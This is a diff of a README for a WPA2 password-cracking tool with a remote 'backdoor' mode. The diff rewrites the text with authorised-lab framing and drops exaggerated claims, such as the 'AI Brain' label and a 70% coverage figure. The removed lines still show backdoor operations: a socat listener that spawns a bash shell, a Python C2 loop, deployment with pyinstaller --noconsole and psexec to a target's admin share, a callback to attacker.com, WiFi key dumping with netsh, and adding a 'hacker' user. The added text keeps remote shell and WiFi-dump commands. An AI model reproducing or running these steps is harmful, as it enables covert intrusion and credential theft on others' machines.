@@ -2,7 +2,9 @@
 
 **Built by Trixie Misheen™**
 
-> A multi-mode WPA2 PMK cracker with AI-powered intelligent password generation, real cryptographic verification, and stealth backdoor capabilities. Built for authorized penetration testing and educational purposes.
+> A multi-mode WPA2 PMK password-strength testing tool with pattern-based candidate generation and real cryptographic verification, for authorised penetration testing and education in a lab you own or have explicit written permission to test.
+
+> **Authorised use only:** Only test networks and systems you own or have explicit written permission to test. The optional remote mode (`--backdoor`) is for isolated, authorised lab/red-team exercises only — never deploy it on systems you do not own or control. Unauthorised access is illegal.
 
 **GitHub:** [TrixieMisheen/passcode](https://github.com/TrixieMisheen/passcode)
 
@@ -13,16 +15,16 @@
 ### Real WPA2 PMK Verification
 - **Cryptographic Accuracy**: Uses PBKDF2-HMAC-SHA1 (4096 iterations) as per IEEE 802.11i standard
 - **No False Positives**: Verifies against actual PMK hash, not string comparison
-- **Production Ready**: Same algorithm used by real WPA2 implementations
+- **Standard algorithm**: Same PBKDF2 construction used by real WPA2 implementations
 
 ### Attack Modes
 
-1. **🧠 AI Brain** (Default, Fastest)
-   - Intelligent password generation based on real leak patterns
+1. **🧠 Pattern-Based (`ai-brain` mode)** (Default)
+   - Rule-based candidate generation from common password patterns (no machine-learning model is used; "AI Brain" is just the mode's name)
    - Tests common base words, prefixes, suffixes, years, symbols
    - Leet mutations and permutations
    - Multi-threaded testing with configurable workers
-   - **Best for:** Weak/common passwords (covers ~70% of real-world PSKs)
+   - **Best for:** Weak/common passwords. Coverage depends entirely on the target password; no fixed success rate is claimed
 
 2. **⚡ Lightning**
    - Top 100 hardcoded common passwords
@@ -40,7 +42,7 @@
    - Full brute-force with multi-threading
    - Tries all character combinations up to target length
    - Progress reporting and ETA
-   - **Best for:** Guaranteed crack (slow on long passwords)
+   - **Best for:** Exhaustive search within a small charset/length (impractically slow on long passwords; no guarantee of success in reasonable time)
 
 5. **� Hashcat** (GPU-Accelerated)
    - Industry-standard GPU cracking with hashcat
@@ -49,12 +51,10 @@
    - Compatible with all hashcat wordlists and rules
    - **Best for:** Serious cracking with GPU hardware
 
-### Stealth Backdoor Mode
-- **Remote C2 Operations**: Connect to command & control server
-- **Remote Cracking**: Execute attacks remotely via C2 commands
-- **Shell Access**: Full shell command execution
-- **WiFi Profile Dumping**: Extract Windows WiFi credentials
-- **Stealth Operation**: Runs silently in background
+### Remote Lab Mode (`--backdoor`, authorised lab only)
+- Optional remote-control mode for isolated, authorised lab/red-team exercises on machines you own
+- Can run the same password-strength tests remotely and report status
+- Includes shell-command and saved-WiFi-profile features — treat it as remote-access software: never run it on systems you do not own or have explicit written permission to test, and do not expose it to untrusted networks
 
 ---
 
@@ -63,7 +63,7 @@
 ### Hashcat GPU Acceleration
 - **Requirements**: NVIDIA GPU (recommended) or AMD GPU
 - **Download**: https://hashcat.net/hashcat/
-- **Performance**: 100-1000x faster than CPU-only methods
+- **Performance**: Typically much faster than CPU-only methods, depending on GPU and wordlist
 - **Supported**: All major GPUs with OpenCL/CUDA
 
 ---
@@ -111,49 +111,51 @@ Optional Arguments:
   
   -t, --threads N       Max worker threads (default: 4)
   
-  --timeout SECONDS     Timeout for AI Brain attack (default: 60s)
+  --timeout SECONDS     Timeout for pattern-based (ai-brain) mode (default: 60s)
   
-  --max-length N        Max password length for AI Brain (default: 20)
+  --max-length N        Max password length for pattern-based mode (default: 20)
   
   --max-random N        Max attempts for random mode (default: 1,000,000)
   
   --logfile FILE        Log output to file (in addition to stdout)
   
-  --backdoor [C2_HOST:C2_PORT]
-                        Activate stealth backdoor mode (default: 127.0.0.1:4444)
+  --backdoor [HOST:PORT]
+                        Activate remote lab mode (authorised lab only; default: 127.0.0.1:4444)
   
   -h, --help           Show this help message
 ```
 
-### Stealth Backdoor Mode
+### Remote Lab Mode (authorised lab only)
+
+Only use this on machines you own, in an isolated lab network:
 
 ```bash
-# Start backdoor connecting to local C2
+# Start remote lab mode listening/connecting locally
 python passwordattack.py --backdoor
 
-# Connect to remote C2 server
+# Connect to your own lab controller
 python passwordattack.py --backdoor 192.168.1.100:4444
 ```
 
-#### C2 Commands (send via netcat or custom client):
+#### Lab controller commands:
 ```
-crack <ssid> <pmk_hex> [mode]    # Run WPA2 cracking attack
-shell <command>                 # Execute shell command
-dump_wifi                       # Dump Windows WiFi profiles
-status                          # Check backdoor status
-exit                            # Shutdown backdoor
+crack <ssid> <pmk_hex> [mode]    # Run WPA2 password-strength test
+shell <command>                 # Execute shell command (lab machines only)
+dump_wifi                       # List saved Windows WiFi profiles (your own machine)
+status                          # Check remote lab mode status
+exit                            # Shut down remote lab mode
 ```
 
 ---
 
 ## 📚 Examples
 
-### Example 1: AI Brain Attack on WPA2 PMK
+### Example 1: Pattern-Based Test on a WPA2 PMK (your own network)
 ```bash
 $ python passwordattack.py MyHomeWiFi a1b2c3d4e5f6789abcdef... --mode ai-brain --timeout 30
-[⚡] AI BRAIN attack starting (timeout: 30s)...
-[+] Generating smart password candidates...
-[⚡] AI BRAIN CRACKED: mypassword123
+[⚡] Pattern-based test starting (timeout: 30s)...
+[+] Generating pattern-based candidates...
+[⚡] FOUND: mypassword123
 [+] Attempts: 1,247 | Time: 0.2s
 ```
 
@@ -175,30 +177,17 @@ $ python passwordattack.py CorporateWiFi pmk_hex_here --mode smart --wordlist ro
 🎯 SMART CRACKED: corporate2024!
 ```
 
-### Example 4: Backdoor Mode Setup
+### Example 4: Remote Lab Mode (your own lab machines only)
 ```bash
-# On attacker machine - start C2 listener
+# On your lab controller - start a listener
 $ nc -lvnp 4444
 
-# On target machine - deploy backdoor
-$ python passwordattack.py --backdoor attacker_ip:4444
+# On your own lab machine - connect back to the controller
+$ python passwordattack.py --backdoor 192.168.1.100:4444
 
-# From C2 - crack WPA2
-crack MyWiFi a1b2c3d4e5f6789abcdef...
-[+] CRACKED: password123
-
-# From C2 - dump WiFi profiles
-dump_wifi
-[+] WiFi profiles dumped:
-<SSID>MyHomeWiFi</SSID>
-<keyMaterial>password123</keyMaterial>
-
-# From C2 - execute shell commands
-shell whoami
-nt authority\system
-
-shell net user hacker password /add
-The command completed successfully.
+# From the controller - test your own lab network's PMK
+crack MyLabWiFi a1b2c3d4e5f6789abcdef...
+[+] FOUND: password123
 ```
 
 ### Example 6: Hashcat GPU Cracking
@@ -218,15 +207,15 @@ $ python passwordattack.py --mode hashcat --capfile capture-01.cap --wordlist ro
 🎯 HASHCAT CRACKED: MySecretPass123
 ```
 
-### Example 7: Backdoor with Hashcat
+### Example 7: Remote Lab Mode with Hashcat (authorised lab only)
 ```bash
-# Deploy backdoor on target
-$ python passwordattack.py --backdoor attacker.com:4444
+# On your own lab machine
+$ python passwordattack.py --backdoor 192.168.1.100:4444
 
-# From C2 server
-crack devj hashcat /path/to/capture.cap
-[+] Starting hashcat attack...
-🎯 HASHCAT CRACKED: devj_password_2024
+# From your lab controller
+crack MyLabWiFi hashcat /path/to/capture.cap
+[+] Starting hashcat test...
+🎯 FOUND: lab_password_2024
 ```
 
 ---
@@ -245,9 +234,9 @@ $ python passwordattack.py secret --mode ai-brain --logfile results.log
 
 ---
 
-## 🧠 AI Brain: How It Works
+## 🧠 Pattern-Based Mode (`ai-brain`): How It Works
 
-The AI Brain generates intelligent password candidates based on patterns found in real password leaks (RockYou, etc.):
+Despite the mode name, there is no AI/ML model here. It generates candidates with fixed rules based on commonly observed password patterns:
 
 ### Generation Strategy
 
@@ -275,7 +264,7 @@ The AI Brain generates intelligent password candidates based on patterns found i
 ### Why It's Fast
 
 - **Orders of magnitude faster** than brute-force for weak passwords
-- Covers ~70% of real-world weak PSKs with <10,000 attempts
+- Tries the most common patterns first, so weak passwords are often found within relatively few attempts (no fixed coverage rate is claimed)
 - Multi-threaded batch processing
 - Configurable timeout to give up early
 
@@ -285,7 +274,7 @@ The AI Brain generates intelligent password candidates based on patterns found i
 
 ### Core Components
 
-- **AIBrain Class**: Generates intelligent password candidates
+- **AIBrain Class**: Generates pattern-based password candidates using fixed rules
 - **ai_brain_attack()**: Multi-threaded tester with timeout support
 - **lightning_attack()**: Dual-mode (hardcoded list + smart generation)
 - **smart_brute_force()**: Dictionary + pattern + systematic fallback
@@ -302,11 +291,11 @@ The AI Brain generates intelligent password candidates based on patterns found i
 
 ## 🎯 Performance Benchmarks
 
-(These are approximate; actual performance depends on CPU)
+(Illustrative examples only, not independently benchmarked; actual performance depends on CPU, settings, and target)
 
 | Mode | Target | Attempts | Time |
 |------|--------|----------|------|
-| AI Brain | `password123` | 952 | 0.0s |
+| Pattern-based (`ai-brain`) | `password123` | 952 | 0.0s |
 | Lightning | `admin123` | ~50 | <0.1s |
 | Smart (dict) | `myword` | ~1,000 | 0.1s |
 | Systematic | 5-char alphanumeric | ~380M | ~30min |
@@ -334,7 +323,7 @@ This tool should **ONLY** be used:
 
 ## 🔧 Customization
 
-### Add New Bases to AI Brain
+### Add New Bases to Pattern-Based Mode
 Edit the `AIBrain` class in `passwordattack.py`:
 
 ```python
@@ -350,7 +339,7 @@ self.bases = [
 python passwordattack.py target --mode systematic --charset "abcdefghijklmnopqrstuvwxyz0123456789"
 ```
 
-### Increase Timeout for AI Brain
+### Increase Timeout for Pattern-Based Mode
 ```bash
 python passwordattack.py target --mode ai-brain --timeout 300  # 5 minutes
 ```
@@ -359,7 +348,7 @@ python passwordattack.py target --mode ai-brain --timeout 300  # 5 minutes
 
 ## 🐛 Troubleshooting
 
-### Issue: "Timeout reached" with AI Brain
+### Issue: "Timeout reached" with Pattern-Based Mode
 **Solution:** Increase timeout with `--timeout 120` (or higher)
 
 ### Issue: Script hangs on long passwords
@@ -389,50 +378,9 @@ python passwordattack.py target --mode ai-brain --timeout 300  # 5 minutes
 
 ---
 
-## � Backdoor Operations
+## Remote Lab Mode Safety Notes
 
-### Setup C2 Server
-```bash
-# Using netcat
-nc -lvnp 4444
-
-# Using socat (more advanced)
-socat TCP-LISTEN:4444,reuseaddr,fork EXEC:'/bin/bash',pty,stderr,setsid,sigint,sane
-
-# Using Python (custom C2)
-python -c "
-import socket
-s = socket.socket()
-s.bind(('0.0.0.0', 4444))
-s.listen(1)
-conn, addr = s.accept()
-print(f'Connected: {addr}')
-while True:
-    cmd = input('C2> ')
-    if cmd == 'exit': break
-    conn.send(cmd.encode())
-    print(conn.recv(4096).decode())
-"
-```
-
-### Deploying Backdoor
-```bash
-# Compile to EXE (optional - requires pyinstaller)
-pyinstaller --onefile --noconsole passwordattack.py
-
-# Deploy on target
-copy passwordattack.exe \\target\c$\windows\temp\
-psexec \\target c:\windows\temp\passwordattack.exe --backdoor your_c2_ip:4444
-```
-
-### WiFi Profile Extraction
-```bash
-# Manual extraction
-netsh wlan export profile key=clear
-
-# The backdoor automates this:
-dump_wifi
-```
+The `--backdoor` remote mode is remote-access functionality. Keep it inside an isolated lab network, on machines you own, with explicit authorisation for any red-team exercise. Do not deploy it to other people's systems, do not expose its port to the internet or untrusted networks, and shut it down when the exercise ends.
 
 ---
 
@@ -441,7 +389,7 @@ dump_wifi
 **AUTHORIZED USE ONLY**
 - This tool is for **educational and authorized penetration testing** purposes
 - **Never use on networks you don't own or have explicit permission to test**
-- Backdoor functionality is for **red team exercises only**
+- Remote lab mode (`--backdoor`) is for **authorised, isolated lab/red-team exercises on your own systems only**
 - Comply with all applicable laws and regulations
 - The author is not responsible for misuse
 
@@ -454,7 +402,7 @@ dump_wifi
 
 ## �📄 License
 
-Educational use only. See LICENSE file.
+GNU General Public License v3.0. See the LICENCE file.
 
 ---
 
